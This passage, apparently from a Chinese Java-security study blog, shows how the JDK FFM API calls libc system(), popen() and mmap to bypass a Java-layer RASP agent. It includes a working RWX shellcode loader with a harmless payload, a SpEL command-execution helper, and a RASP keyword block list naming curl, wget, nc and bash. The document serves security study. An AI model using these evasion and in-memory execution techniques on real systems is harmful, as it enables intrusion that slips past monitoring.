+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text"> grep -E &quot;clone|execve&quot; trace_ffm.txt | grep -v &quot;java&quot; | tail -10</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780563207122-4a8cc962-035f-4f66-8d79-8c47d3d4c273.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<div class="table-wrap"><table><thead><tr><th style="text-align:center"><strong>&lt;font style="color:rgb(86, 83, 78);"&gt;维度&lt;/font&gt;</strong></th><th style="text-align:center"><strong>&lt;font style="color:rgb(86, 83, 78);"&gt;传统 Runtime.exec()&lt;/font&gt;</strong></th><th style="text-align:center"><strong>&lt;font style="color:rgb(86, 83, 78);"&gt;FFM API system()&lt;/font&gt;</strong></th></tr></thead><tbody><tr><td style="text-align:center">&lt;font style="color:rgb(86, 83, 78);"&gt;clone3 发起者&lt;/font&gt;</td><td style="text-align:center"><code>&lt;font style=&quot;color:rgb(86, 83, 78);background-color:rgb(244, 243, 240);&quot;&gt;ProcessImpl.forkAndExec()&lt;/font&gt;</code>&lt;font style="color:rgb(86, 83, 78);"&gt; &lt;/font&gt;&lt;font style="color:rgb(86, 83, 78);"&gt;(JNI)&lt;/font&gt;</td><td style="text-align:center">&lt;font style="color:rgb(86, 83, 78);"&gt;libc&lt;/font&gt;&lt;font style="color:rgb(86, 83, 78);"&gt; &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(86, 83, 78);background-color:rgb(244, 243, 240);&quot;&gt;system()&lt;/font&gt;</code>&lt;font style="color:rgb(86, 83, 78);"&gt; &lt;/font&gt;&lt;font style="color:rgb(86, 83, 78);"&gt;(Native)&lt;/font&gt;</td></tr><tr><td style="text-align:center">&lt;font style="color:rgb(86, 83, 78);"&gt;clone3 标志&lt;/font&gt;</td><td style="text-align:center">`&lt;font style="color:rgb(86, 83, 78);background-color:rgb(244, 243, 240);"&gt;CLONE_VM</td><td style="text-align:center">CLONE_VFORK&lt;/font&gt;`</td></tr><tr><td style="text-align:center">&lt;font style="color:rgb(86, 83, 78);"&gt;execve 目标&lt;/font&gt;</td><td style="text-align:center">&lt;font style="color:rgb(86, 83, 78);"&gt;直接&lt;/font&gt;&lt;font style="color:rgb(86, 83, 78);"&gt; &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(86, 83, 78);background-color:rgb(244, 243, 240);&quot;&gt;/usr/bin/id&lt;/font&gt;</code></td><td style="text-align:center">&lt;font style="color:rgb(86, 83, 78);"&gt;先&lt;/font&gt;&lt;font style="color:rgb(86, 83, 78);"&gt; &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(86, 83, 78);background-color:rgb(244, 243, 240);&quot;&gt;/bin/sh&lt;/font&gt;</code>&lt;font style="color:rgb(86, 83, 78);"&gt;，再由 sh 派生&lt;/font&gt;&lt;font style="color:rgb(86, 83, 78);"&gt; &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(86, 83, 78);background-color:rgb(244, 243, 240);&quot;&gt;id&lt;/font&gt;</code>&lt;font style="color:rgb(86, 83, 78);"&gt;、&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(86, 83, 78);background-color:rgb(244, 243, 240);&quot;&gt;whoami&lt;/font&gt;</code></td></tr><tr><td style="text-align:center">&lt;font style="color:rgb(86, 83, 78);"&gt;进程链&lt;/font&gt;</td><td style="text-align:center"><code>&lt;font style=&quot;color:rgb(86, 83, 78);background-color:rgb(244, 243, 240);&quot;&gt;java → id&lt;/font&gt;</code>&lt;font style="color:rgb(86, 83, 78);"&gt;（2层）&lt;/font&gt;</td><td style="text-align:center"><code>&lt;font style=&quot;color:rgb(86, 83, 78);background-color:rgb(244, 243, 240);&quot;&gt;java → sh → id / whoami&lt;/font&gt;</code>&lt;font style="color:rgb(86, 83, 78);"&gt;（3层）&lt;/font&gt;</td></tr><tr><td style="text-align:center">&lt;font style="color:rgb(86, 83, 78);"&gt;Java 层入口&lt;/font&gt;</td><td style="text-align:center"><code>&lt;font style=&quot;color:rgb(86, 83, 78);background-color:rgb(244, 243, 240);&quot;&gt;ProcessBuilder.start()&lt;/font&gt;</code>&lt;font style="color:rgb(86, 83, 78);"&gt; &lt;/font&gt;&lt;font style="color:rgb(86, 83, 78);"&gt;→&lt;/font&gt;&lt;font style="color:rgb(86, 83, 78);"&gt; &lt;/font&gt;<code>&lt;font style=&quot;color:rgb(86, 83, 78);background-color:rgb(244, 243, 240);&quot;&gt;ProcessImpl&lt;/font&gt;</code></td><td style="text-align:center"><code>&lt;font style=&quot;color:rgb(86, 83, 78);background-color:rgb(244, 243, 240);&quot;&gt;MethodHandle.invoke()&lt;/font&gt;</code>&lt;font style="color:rgb(86, 83, 78);"&gt; &lt;/font&gt;&lt;font style="color:rgb(86, 83, 78);"&gt;→ 无 Java 类参与&lt;/font&gt;</td></tr></tbody></table></div>
+<p><strong>&lt;font style="color:rgb(86, 83, 78);"&gt;也可以自己尝试利用jstack或者idea在调用栈层面去分析这两之间的区别&lt;/font&gt;</strong></p>
+<p><strong>&lt;font style="color:rgb(86, 83, 78);"&gt;&lt;/font&gt;</strong></p>
+<h2 id="ltfont-stylecolorrgb86-83-78gtrasp绕过对比验证ltfontgt">&lt;font style="color:rgb(86, 83, 78);"&gt;RASP绕过对比验证&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb86-83-78gtrasp绕过对比验证ltfontgt" aria-hidden="true">#</a></h2>
+<h4 id="agent实现">Agent实现<a class="anchor" href="#agent实现" aria-hidden="true">#</a></h4>
+<p>strace证明了系统调用层的差异，本节进一步通过编写轻量级 RASP Agent 来验证 Java 层的防护效果。</p>
+<p>这个Agent通过字节码插桩的形式拦截所有通过ProcessBuilder发起的命令执行，通过Byte Buddy来实现</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">&lt;dependencies&gt;                                                                                                               
+      &lt;dependency&gt;                                                                                                             
+          &lt;groupId&gt;net.bytebuddy&lt;/groupId&gt;                                                                                     
+          &lt;artifactId&gt;byte-buddy&lt;/artifactId&gt;                                                                                  
+          &lt;version&gt;1.17.5&lt;/version&gt;                                                                                            
+      &lt;/dependency&gt;                                                                                                            
+                                                                                                                               
+      &lt;dependency&gt;                                                                                                             
+          &lt;groupId&gt;net.bytebuddy&lt;/groupId&gt;                                                                                     
+          &lt;artifactId&gt;byte-buddy-agent&lt;/artifactId&gt;                                                                            
+          &lt;version&gt;1.17.5&lt;/version&gt;                                                                                            
+      &lt;/dependency&gt;                                                                                                            
+  &lt;/dependencies&gt;</code></pre></figure>
+<p>通过拦截ProcessImpl来实现，Runtime.exec和ProcessBuilder.start最终都会执行到这里</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.agent.Bytebuddy;
+
+import net.bytebuddy.agent.builder.AgentBuilder;
+import net.bytebuddy.asm.Advice;
+import net.bytebuddy.matcher.ElementMatchers;
+
+import java.lang.instrument.Instrumentation;
+import java.util.Arrays;
+import java.util.Locale;
+
+public class RaspAgent {
+
+    public static void premain(String agentArgs, Instrumentation inst) {
+        System.err.println(&quot;[RASP] premain loaded&quot;);
+        install(inst);
+    }
+
+    public static void agentmain(String agentArgs, Instrumentation inst) {
+        System.err.println(&quot;[RASP] agentmain loaded&quot;);
+        install(inst);
+    }
+
+    private static void install(Instrumentation inst) {
+        new AgentBuilder.Default()
+                .ignore(ElementMatchers.none())
+                .with(AgentBuilder.RedefinitionStrategy.RETRANSFORMATION)
+                .with(AgentBuilder.Listener.StreamWriting.toSystemError().withTransformationsOnly())
+                .type(ElementMatchers.named(&quot;java.lang.ProcessImpl&quot;))
+                .transform((builder, typeDescription, classLoader, module, protectionDomain) -&gt;
+                        builder.visit(Advice.to(ProcessImplStartAdvice.class)
+                                .on(ElementMatchers.named(&quot;start&quot;))))
+                .installOn(inst);
+
+        System.err.println(&quot;[RASP] ProcessImpl hook installed&quot;);
+    }
+
+    public static class ProcessImplStartAdvice {
+
+        @Advice.OnMethodEnter
+        public static void enter(@Advice.Argument(0) String[] cmdarray) {
+            String command = Arrays.toString(cmdarray);
+            String lower = command.toLowerCase(Locale.ROOT);
+
+            System.err.println(&quot;[RASP] ProcessImpl.start(): &quot; + command);
+
+            if (lower.contains(&quot;cmd&quot;)
+                    || lower.contains(&quot;powershell&quot;)
+                    || lower.contains(&quot;bash&quot;)
+                    || lower.contains(&quot;sh&quot;)
+                    || lower.contains(&quot;whoami&quot;)
+                    || lower.contains(&quot;id&quot;)
+                    || lower.contains(&quot;curl&quot;)
+                    || lower.contains(&quot;wget&quot;)
+                    || lower.contains(&quot;nc&quot;)
+                    || lower.contains(&quot;netcat&quot;)) {
+                throw new SecurityException(&quot;[RASP] blocked process command: &quot; + command);
+            }
+        }
+    }
+}</code></pre></figure>
+<p>打包成Agent.jar，注意MF文件要正确</p>
+<p>当然，你也可以通过SecurityManager来实现拦截，不过sm在jdk17+标记为<code>@Deprecated(forRemoval=true)</code>，JDK 18+ 需要显式添加 <code>-Djava.security.manager=allow</code> 才能使用。</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">import java.lang.instrument.Instrumentation;
+
+ public class SimpleRasp {
+ 
+     @SuppressWarnings(&quot;removal&quot;)
+     public static void premain(String agentArgs, Instrumentation inst) {
+         System.out.println(&quot;[RASP] 命令执行防护已加载&quot;);
+ 
+         System.setSecurityManager(new SecurityManager() {
+             @Override
+             public void checkExec(String cmd) {
+                 String caller = Thread.currentThread().getStackTrace()[3].getClassName();
+                 System.out.println(&quot;[RASP] *** 拦截命令执行 ***&quot;);
+                 System.out.println(&quot;[RASP]   命令: &quot; + cmd);
+                 System.out.println(&quot;[RASP]   调用者: &quot; + caller);
+                 throw new SecurityException(&quot;[RASP] 命令执行已阻止: &quot; + cmd);
+             }
+ 
+             @Override
+             public void checkPermission(java.security.Permission perm) { }
+             @Override
+             public void checkPermission(java.security.Permission perm, Object ctx) { }
+         });
+     }
+ }</code></pre></figure>
+<h4 id="对比测试程序">对比测试程序<a class="anchor" href="#对比测试程序" aria-hidden="true">#</a></h4>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">import java.lang.foreign.*;
+import java.lang.invoke.MethodHandle;
+
+public class RaspBypassTest {
+
+    public static void main(String[] args) throws Throwable {
+
+        System.out.println(&quot;===== 测试1: Runtime.exec() =====&quot;);
+        try {
+            Process p = Runtime.getRuntime().exec(new String[]{&quot;/usr/bin/id&quot;});
+            p.getInputStream().transferTo(System.out);
+            p.waitFor();
+            System.out.println(&quot;[+] Runtime.exec() 执行成功&quot;);
+        } catch (SecurityException e) {
+            System.out.println(&quot;[-] 被 RASP 拦截: &quot; + e.getMessage());
+        }
+
+        System.out.println();
+
+        System.out.println(&quot;===== 测试2: ProcessBuilder =====&quot;);
+        try {
+            Process p = new ProcessBuilder(&quot;/usr/bin/id&quot;).start();
+            p.getInputStream().transferTo(System.out);
+            p.waitFor();
+            System.out.println(&quot;[+] ProcessBuilder 执行成功&quot;);
+        } catch (SecurityException e) {
+            System.out.println(&quot;[-] 被 RASP 拦截: &quot; + e.getMessage());
+        }
+
+        System.out.println();
+
+        System.out.println(&quot;===== 测试3: FFM API system() =====&quot;);
+        try {
+            Linker linker = Linker.nativeLinker();
+            SymbolLookup lookup = linker.defaultLookup();
+            MemorySegment systemAddr = lookup.find(&quot;system&quot;).orElseThrow();
+            MethodHandle systemHandle = linker.downcallHandle(
+                    systemAddr,
+                    FunctionDescriptor.of(ValueLayout.JAVA_INT, ValueLayout.ADDRESS)
+            );
+            try (Arena arena = Arena.ofConfined()) {
+                MemorySegment cmd = arena.allocateUtf8String(&quot;id&quot;);
+                int ret = (int) systemHandle.invoke(cmd);
+                System.out.println(&quot;[+] FFM API system() 执行成功，返回值: &quot; + ret);
+            }
+        } catch (SecurityException e) {
+            System.out.println(&quot;[-] 被 RASP 拦截: &quot; + e.getMessage());
+        }
+    }
+}</code></pre></figure>
+<h4 id="验证">验证<a class="anchor" href="#验证" aria-hidden="true">#</a></h4>
+<p>编译测试程序</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">javac.exe --enable-preview --source 21 .\RaspBypassTest.java</code></pre></figure>
+<p>挂载Rasp Agent运行</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">java --enable-preview -javaagent:moon5\fun\agent.jar -cp . moon5.fun.RaspBypassTest</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780574848127-a9ae010b-84ef-4677-9d70-5415462c6f51.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="shellcode内存加载与执行">shellcode内存加载与执行<a class="anchor" href="#shellcode内存加载与执行" aria-hidden="true">#</a></h2>
+<p><code>system()</code> 虽然绕过了 Java 层 RASP，但内部仍会 fork 子进程，主机 EDR 可以捕获进程创建事件。本节更进一步——用 FFM API 调用 <code>mmap()</code> 分配可执行内存，直接在 JVM 进程内执行 Shellcode，不产生任何子进程。</p>
+<p>mmap就是内存映射，通常指将一个文件或者设备的一段内容映射到进程的虚拟内存地址空间里</p>
+<p>我们可以通过FFM API调用mmap，以 <code>PROT_READ|PROT_WRITE|PROT_EXEC</code> (0x7) 权限分配内存 ，将 Shellcode 字节写入该内存，最后将内存地址作为函数指针，通过 <code>downcallHandle()</code> 包装为 <code>MethodHandle</code> 并调用 </p>
+<h3 id="shellcode说明">shellcode说明<a class="anchor" href="#shellcode说明" aria-hidden="true">#</a></h3>
+<p>使用一段无害的 x86_64 Linux Shellcode，功能是调用 <code>write(1, &quot;FFM_PWN\n&quot;, 8)</code> 向标准输出打印字符串后正常返回。</p>
+<p>手写汇编对照：</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780628535188-f9c036cf-0786-4643-953f-54f9245241dd.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>编译后的机器码字节序列：</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780628547598-6c857373-3f99-4d60-a310-8f5333eaf8f8.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<blockquote><p>RIP 偏移量计算：<code>lea rsi, [rip+0x08]</code> 中的 0x08 是从下一条指令（<code>mov edx</code>）到字符串数据的距离。<code>lea</code> 指令执行时 RIP 指向下一条指令（偏移17），字符串起始于偏移25，差值 = 25 - 17 = 8 = 0x08。这里务必算准，偏移错误会导致 Segmentation Fault。</p></blockquote>
+<p>如果需要自行验证，可以用 <code>ndisasm</code> 反汇编确认：</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text"># 将 Java byte 数组中的字节写入文件
+ printf &#x27;\xB8\x01\x00\x00\x00\xBF\x01\x00\x00\x00\x48\x8D\x35\x08\x00\x00\x00\xBA\x08\x00\x00\x00\x0F\x05\xC3\x46\x46\x4D\x5F\x50\x57\x4E\x0A&#x27; &gt; /tmp/sc.bin
+ 
+ # 反汇编验证
+ ndisasm -b 64 /tmp/sc.bin</code></pre></figure>
+<p> <code>[rel 0x19]</code> 就是绝对地址 0x19 = 25，正是字符串 "FFM_PWN\n" 的起始位置，验证通过。</p>
+<h3 id="代码实现-1">代码实现<a class="anchor" href="#代码实现-1" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">import java.lang.foreign.*;
+ import java.lang.invoke.MethodHandle;
+ 
+ /**
+  * FFM API Shellcode 加载器
+  * 通过 mmap 分配 RWX 内存，写入 shellcode 并执行
+  */
+ public class FfmShellcodeLoader {
+ 
+     public static void main(String[] args) throws Throwable {
+         Linker linker = Linker.nativeLinker();
+         SymbolLookup lookup = linker.defaultLookup();
+ 
+         // ===== 获取 mmap / munmap 函数句柄 =====
+ 
+         // void *mmap(void *addr, size_t length, int prot,
+         //            int flags, int fd, off_t offset)
+         MethodHandle mmap = linker.downcallHandle(
+                 lookup.find(&quot;mmap&quot;).orElseThrow(),
+                 FunctionDescriptor.of(
+                         ValueLayout.ADDRESS,        // 返回值: void*
+                         ValueLayout.ADDRESS,        // addr
+                         ValueLayout.JAVA_LONG,      // length (size_t)
+                         ValueLayout.JAVA_INT,       // prot
+                         ValueLayout.JAVA_INT,       // flags
+                         ValueLayout.JAVA_INT,       // fd
+                         ValueLayout.JAVA_LONG       // offset (off_t)
+                 )
+         );
+ 
+         // int munmap(void *addr, size_t length)
+         MethodHandle munmap = linker.downcallHandle(
+                 lookup.find(&quot;munmap&quot;).orElseThrow(),
+                 FunctionDescriptor.of(
+                         ValueLayout.JAVA_INT,
+                         ValueLayout.ADDRESS,
+                         ValueLayout.JAVA_LONG
+                 )
+         );
+ 
+         // ===== 定义 shellcode =====
+         // x86_64 Linux: write(1, &quot;FFM_PWN\n&quot;, 8) + ret
+         byte[] shellcode = {
+                 (byte)0xB8, 0x01, 0x00, 0x00, 0x00,                // mov eax, 1
+                 (byte)0xBF, 0x01, 0x00, 0x00, 0x00,                // mov edi, 1
+                 0x48, (byte)0x8D, 0x35, 0x08, 0x00, 0x00, 0x00,    // lea rsi, [rip+0x08]
+                 (byte)0xBA, 0x08, 0x00, 0x00, 0x00,                // mov edx, 8
+                 0x0F, 0x05,                                         // syscall
+                 (byte)0xC3,                                         // ret
+                 0x46, 0x46, 0x4D, 0x5F, 0x50, 0x57, 0x4E, 0x0A     // &quot;FFM_PWN\n&quot;
+         };
+ 
+         long pageSize = 4096;
+ 
+         // Linux mmap 常量
+         int PROT_READ  = 0x1;
+         int PROT_WRITE = 0x2;
+         int PROT_EXEC  = 0x4;
+         int MAP_PRIVATE   = 0x02;
+         int MAP_ANONYMOUS = 0x20;
+ 
+         // ===== 分配 RWX 内存 =====
+         MemorySegment execMem = ((MemorySegment) mmap.invoke(
+                 MemorySegment.NULL,                         // addr: 由内核决定
+                 pageSize,                                   // length: 一页
+                 PROT_READ | PROT_WRITE | PROT_EXEC,         // prot: RWX (0x7)
+                 MAP_PRIVATE | MAP_ANONYMOUS,                // flags: 0x22
+                 -1,                                         // fd: 无文件映射
+                 0L                                          // offset
+         )).reinterpret(pageSize);
+         // reinterpret() 将零长度返回段扩展为 pageSize，使其可读写
+ 
+         System.out.println(&quot;[*] mmap 分配 RWX 内存成功&quot;);
+         System.out.println(&quot;    地址: 0x&quot; + Long.toHexString(execMem.address()));
+         System.out.println(&quot;    大小: &quot; + pageSize + &quot; bytes&quot;);
+         System.out.println(&quot;    权限: PROT_READ|PROT_WRITE|PROT_EXEC (0x7)&quot;);
+ 
+         // ===== 写入 shellcode =====
+         // copyFrom 将源 MemorySegment 的全部内容复制到目标
+         execMem.copyFrom(MemorySegment.ofArray(shellcode));
+         System.out.println(&quot;[*] Shellcode 写入完成，大小: &quot; + shellcode.length + &quot; bytes&quot;);
+ 
+         // ===== 执行 shellcode =====
+         // 将内存地址包装为 void(void) 函数指针并调用
+         MethodHandle shellcodeFunc = linker.downcallHandle(
+                 execMem,
+                 FunctionDescriptor.ofVoid()
+         );
+ 
+         System.out.println(&quot;[*] 执行 Shellcode...&quot;);
+         shellcodeFunc.invoke();
+         System.out.println(&quot;[*] Shellcode 执行完毕，JVM 进程存活&quot;);
+ 
+         // ===== 清理 =====
+         int ret = (int) munmap.invoke(execMem, pageSize);
+         System.out.println(&quot;[*] munmap 返回: &quot; + ret + &quot; (0=成功)&quot;);
+     }
+ }</code></pre></figure>
+<p>编译运行</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780628832374-015233cb-c43b-4aab-a3f9-2afabcf96287.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="spel场景下的ffm-api利用">SpEL场景下的FFM API利用<a class="anchor" href="#spel场景下的ffm-api利用" aria-hidden="true">#</a></h2>
+<p>本节我们之间看代码实现吧，也没有什么技术原理可讲的</p>
+<p>SpEL 支持通过 <code>T()</code> 操作符引用 Java 类型和静态方法，支持链式调用，我们可以通过使用 <code>popen()</code> + <code>fgets()</code> 组合来获得回显</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun;
+
+import java.lang.foreign.*;
+import java.lang.invoke.MethodHandle;
+
+public class FfmPopenExec {
+
+    public static String execWithOutput(String command) throws Throwable {
+        Linker linker = Linker.nativeLinker();
+        SymbolLookup lookup = linker.defaultLookup();
+
+        MethodHandle popen = linker.downcallHandle(
+                lookup.find(&quot;popen&quot;).orElseThrow(),
+                FunctionDescriptor.of(ValueLayout.ADDRESS,
+                        ValueLayout.ADDRESS, ValueLayout.ADDRESS)
+        );
+
+        MethodHandle fgets = linker.downcallHandle(
+                lookup.find(&quot;fgets&quot;).orElseThrow(),
+                FunctionDescriptor.of(ValueLayout.ADDRESS,
+                        ValueLayout.ADDRESS, ValueLayout.JAVA_INT,
+                        ValueLayout.ADDRESS)
+        );
+
+        MethodHandle pclose = linker.downcallHandle(
+                lookup.find(&quot;pclose&quot;).orElseThrow(),
+                FunctionDescriptor.of(ValueLayout.JAVA_INT,
+                        ValueLayout.ADDRESS)
+        );
+
+        try (Arena arena = Arena.ofConfined()) {
+            MemorySegment cmdSeg = arena.allocateUtf8String(command);
+            MemorySegment modeSeg = arena.allocateUtf8String(&quot;r&quot;);
+
+            MemorySegment fp = (MemorySegment) popen.invoke(cmdSeg, modeSeg);
+            if (fp.address() == 0) {
+                return &quot;popen() failed&quot;;
+            }
+            fp = fp.reinterpret(8);
+
+            MemorySegment buf = arena.allocate(4096);
+            StringBuilder output = new StringBuilder();
+
+            while (true) {
+                MemorySegment result = (MemorySegment) fgets.invoke(buf, 4096, fp);
+                if (result.address() == 0) break;
+                output.append(buf.getUtf8String(0));
+            }
+
+            pclose.invoke(fp);
+            return output.toString();
+        }
+    }
+
+    public static void main(String[] args) throws Throwable {
+        System.out.println(&quot;[*] 执行 &#x27;whoami&#x27;:&quot;);
+        String output = execWithOutput(&quot;whoami&quot;);
+        System.out.println(output);
+    }
+}</code></pre></figure>
+  </div>
+  <div class="pager"><a class="pager-item prev" href="dq7sz6k07hbnai0z.html"><span>← 更新一篇</span><b>JDK21强封装突破</b></a><a class="pager-item next" href="taa6qstwg5a4fo1w.html"><span>更早一篇 →</span><b>JEP技术解析与绕过</b></a></div>
+</article>
+<aside class="toc-wrap"><div class="toc" id="toc"><p class="toc-title">本页目录</p><ul><li class="toc-l2"><a href="#调用流程">调用流程</a></li><li class="toc-l2"><a href="#与jni的差异">与JNI的差异</a></li><li class="toc-l2"><a href="#搭建漏洞环境">搭建漏洞环境</a></li><li class="toc-l3"><a href="#项目结构">项目结构</a></li><li class="toc-l3"><a href="#编译运行">编译运行</a></li><li class="toc-l2"><a href="#ffm-api-直调libc执行系统命令">FFM API 直调libc执行系统命令</a></li><li class="toc-l3"><a href="#代码实现">代码实现</a></li><li class="toc-l2"><a href="#fork-execve-精细控制">fork + execve 精细控制</a></li><li class="toc-l2"><a href="#strace验证执行链差异">strace验证执行链差异</a></li><li class="toc-l3"><a href="#传统runtimeexec的strace输出">传统Runtime.exec的strace输出</a></li><li class="toc-l3"><a href="#ffm-api方式的strace输出">FFM API方式的strace输出</a></li><li class="toc-l2"><a href="#ltfont-stylecolorrgb86-83-78gtrasp绕过对比验证ltfontgt">&amp;lt;font style=&quot;color:rgb(86, 83, 78);&quot;&amp;gt;RASP绕过对比验证&amp;lt;/font&amp;gt;</a></li><li class="toc-l2"><a href="#shellcode内存加载与执行">shellcode内存加载与执行</a></li><li class="toc-l3"><a href="#shellcode说明">shellcode说明</a></li><li class="toc-l3"><a href="#代码实现-1">代码实现</a></li><li class="toc-l2"><a href="#spel场景下的ffm-api利用">SpEL场景下的FFM API利用</a></li></ul><a class="toc-top" href="#top">↑ 回到顶部</a></div></aside>
+</main>
+<footer class="footer">
+  <div class="footer-wave" aria-hidden="true">
+    <svg viewBox="0 0 1440 60" preserveAspectRatio="none"><path d="M0,32 C240,4 420,56 700,34 C960,14 1180,54 1440,26 L1440,60 L0,60 Z"/></svg>
+  </div>
+  <div class="footer-inner">
+    <div class="footer-brand">
+      <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+      <div><b>月笔记</b><p>moon 的 Java 安全学习笔记：反序列化、利用链、代码审计、内存马、RASP 与 Web 安全实战。</p></div>
+    </div>
+    <div class="footer-links">
+      <a href="../notes/index.html">全部笔记</a>
+      <a href="../about.html">关于本站</a>
+      <a href="https://www.yuque.com/jiangyueshi-xoot8/eptvim" target="_blank" rel="noopener noreferrer">语雀原站 ↗</a>
+      <a href="../feed.xml">RSS</a>
+    </div>
+    <p class="footer-meta">© 2026 moon · 由 <code>build.py</code> 生成 · 笔记同步自语雀</p>
+  </div>
+  <div class="footer-cat" aria-hidden="true">
+  <svg viewBox="0 0 132 104">
+    <defs>
+      <linearGradient id="fcf" x1="0" y1="0" x2="0.8" y2="1">
+        <stop offset="0" stop-color="#2b3155"/><stop offset="1" stop-color="#12162c"/>
+      </linearGradient>
+    </defs>
+    <path d="M36 46 27 14l26 12z" fill="url(#fcf)"/>
+    <path d="M96 46 105 14 79 26z" fill="url(#fcf)"/>
+    <path d="M38 43 33 22l18 9z" fill="#ff9cc0"/>
+    <path d="M94 43 99 22 81 31z" fill="#ff9cc0"/>
+    <path d="M66 26c-24 0-41 17-41 38 0 21 18 34 41 34s41-13 41-34c0-21-17-38-41-38z" fill="url(#fcf)"/>
+    <g class="fc-eyes">
+      <ellipse cx="49" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="83" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="49" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <ellipse cx="83" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <circle cx="51.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+      <circle cx="85.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+    </g>
+    <circle cx="31" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <circle cx="101" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <path d="M66 74l4.2 3.6-4.2 3.6-4.2-3.6z" fill="#ff7fb0"/>
+    <path d="M28 68H16M30 76l-11 3M104 68h12M102 76l11 3" fill="none" stroke="#4a5074" stroke-width="2" stroke-linecap="round"/>
+    <ellipse cx="50" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+    <ellipse cx="82" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+  </svg>
+</div>
+</footer>
+<button class="to-top" id="toTop" type="button" aria-label="回到顶部">↑</button>
+<div class="search-modal" id="searchModal" hidden>
+  <div class="sm-backdrop" data-search-close></div>
+  <div class="sm-panel" role="dialog" aria-modal="true" aria-label="站内搜索">
+    <div class="sm-input-row">
+      <span class="sm-icon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></span>
+      <input id="searchInput" type="text" placeholder="搜索标题、分类或正文…" autocomplete="off" spellcheck="false">
+      <kbd>Esc</kbd>
+    </div>
+    <div class="sm-results" id="searchResults"></div>
+    <div class="sm-foot"><span><kbd>↑</kbd><kbd>↓</kbd> 选择</span><span><kbd>Enter</kbd> 打开</span><span id="searchHint">全文检索</span></div>
+  </div>
+</div>
+<script src="../assets/app.js" defer></script>
+</body>
+</html>
